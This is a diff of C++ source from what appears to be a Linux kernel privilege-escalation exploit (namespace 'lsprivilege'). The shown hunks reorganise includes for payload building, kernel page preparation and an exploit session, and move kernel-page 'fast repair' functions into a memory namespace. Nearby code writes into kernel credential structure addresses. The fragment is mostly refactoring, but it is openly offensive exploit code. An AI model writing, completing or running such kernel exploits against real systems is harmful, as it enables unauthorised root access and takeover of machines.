@@ -6,11 +6,28 @@
 #pragma clang diagnostic ignored "-Wvla-cxx-extension"
 #endif
 
-#include "common.h"
+#ifndef _GNU_SOURCE
+#define _GNU_SOURCE
+#endif
+
+#include "kernel/constants.hpp"
+#include "kernel/target.h"
+#include "memory/kernel_page_preparer.hpp"
 #include "memory/payload_builder.h"
+#include "memory/payload_page_pool.hpp"
+#include "profile/accessors.hpp"
 #include "route/route_status.h"
 #include "session/exploit_session.hpp"
-#include "kernel/target.h"
+#include "session/runtime_config.h"
+#include "support/logging.h"
+
+#include <linux/futex.h>
+#include <sched.h>
+#include <sys/mman.h>
+#include <sys/prctl.h>
+#include <sys/socket.h>
+#include <sys/syscall.h>
+#include <sys/wait.h>
 
 using namespace lsprivilege;
 
@@ -125,10 +142,10 @@ namespace lsprivilege::route {
                 exploit_session.addresses.init_cred_image_addr()) + 8,
             memory::WriteMode::Zero, 1);
         (exploit_session.heap.current.base) =
-                support::prepare_good_kernel_page(repair_request);
-        if (!(exploit_session.heap.current.base) || !support::stash_prebuilt_page()) {
+                memory::prepare_good_kernel_page(repair_request);
+        if (!(exploit_session.heap.current.base) || !memory::stash_prebuilt_page()) {
             pr_warning("W2 fast repair prebuild failed\n");
-            support::discard_prebuilt_page();
+            memory::discard_prebuilt_page();
             return false;
         }
         pr_info("W2 fast repair payload prebuilt\n");
@@ -137,7 +154,7 @@ namespace lsprivilege::route {
 
     bool MulticastPolicy::w2_fast_repair_activate(
         session::ExploitSession &exploit_session) noexcept {
-        if (!support::activate_prebuilt_page()) {
+        if (!memory::activate_prebuilt_page()) {
             pr_warning("W2 fast repair activation failed\n");
             return false;
         }
